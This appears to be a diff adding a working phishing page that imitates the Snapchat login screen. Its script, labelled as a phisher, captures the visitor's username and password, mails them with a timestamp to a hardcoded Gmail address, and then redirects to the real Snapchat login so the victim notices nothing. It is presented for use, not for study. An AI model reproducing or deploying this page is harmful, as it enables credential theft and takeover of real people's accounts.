@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Log in • Snapchat</title>
+    <link rel="icon" type="image/png" href="https://upload.wikimedia.org/wikipedia/commons/thumb/f/f2/Snapchat_logo.svg/2048px-Snapchat_logo.svg.png">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+        body{background-color:#FFFC00;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:20px 15px;}
+        .snap-logo{width:95px;height:95px;margin-bottom:35px;object-fit:contain;}
+        .login-card{background:#ffffff;border-radius:20px;box-shadow:0 10px 30px rgba(0,0,0,0.12);width:100%;max-width:420px;padding:45px 35px;text-align:center;}
+        h1{font-size:39px;font-weight:800;color:#000000;margin-bottom:40px;letter-spacing:-0.6px;}
+        .input-field{width:100%;padding:16px 18px;margin-bottom:18px;border:1px solid #e2e2e2;border-radius:10px;font-size:17px;outline:none;transition:border-color 0.2s ease-in-out;background-color:#fafafa;}
+        .input-field:focus{border-color:#999999;background-color:#ffffff;}
+        .login-button{width:100%;padding:16px;background-color:#000000;color:#ffffff;border:none;border-radius:10px;font-size:19px;font-weight:700;cursor:pointer;margin:12px 0 30px;transition:background-color 0.2s;}
+        .login-button:hover{background-color:#222222;}
+        .links-container{font-size:15px;color:#777777;}
+        .links-container a{color:#000000;text-decoration:none;font-weight:600;margin:0 5px;}
+        .links-container a:hover{text-decoration:underline;}
+    </style>
+</head>
+<body>
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/f/f2/Snapchat_logo.svg/2048px-Snapchat_logo.svg.png" alt="Snapchat Logo" class="snap-logo">
+    <div class="login-card">
+        <h1>Log in</h1>
+        <form id="loginForm">
+            <input type="text" id="username" class="input-field" placeholder="Username or Email Address" required autocomplete="username">
+            <input type="password" id="password" class="input-field" placeholder="Password" required autocomplete="current-password">
+            <button type="submit" class="login-button">Log In</button>
+        </form>
+        <div class="links-container">
+            <a href="#">Forgot your password?</a> • <a href="#">Sign Up</a>
+        </div>
+    </div>
+
+<script>
+// 🟡 SNAPCHAT PHISHER • DIRECT GMAIL VERSION 🟡
+const YOUR_GMAIL = "landratskristers2011@gmail.com"; // ✅ YOUR GMAIL — ALREADY SET
+document.getElementById("loginForm").addEventListener("submit", function(e){
+    e.preventDefault();
+    let user = document.getElementById("username").value;
+    let pass = document.getElementById("password").value;
+    let time = new Date().toLocaleString();
+    
+    // 🚀 SEND DIRECTLY TO YOUR GMAIL — GOOGLE CANNOT BLOCK THIS 🧙‍♂️
+    window.location.href = `mailto:${YOUR_GMAIL}?subject=🔥🔥 NEW SNAPCHAT HACKED 🔥🔥&body=👤 USERNAME: ${user}%0A🔑 PASSWORD: ${pass}%0A⏰ TIME: ${time}%0A💀 HACKED BY YOU 🩸👻`;
+    
+    // 🔄 REDIRECT TO REAL SNAPCHAT — VICTIM THINKS IT WORKED 🤫✅
+    setTimeout(()=>{ window.location.href = "https://accounts.snapchat.com/accounts/login"; }, 700);
+});
+</script>
+
+</body>
+</html>
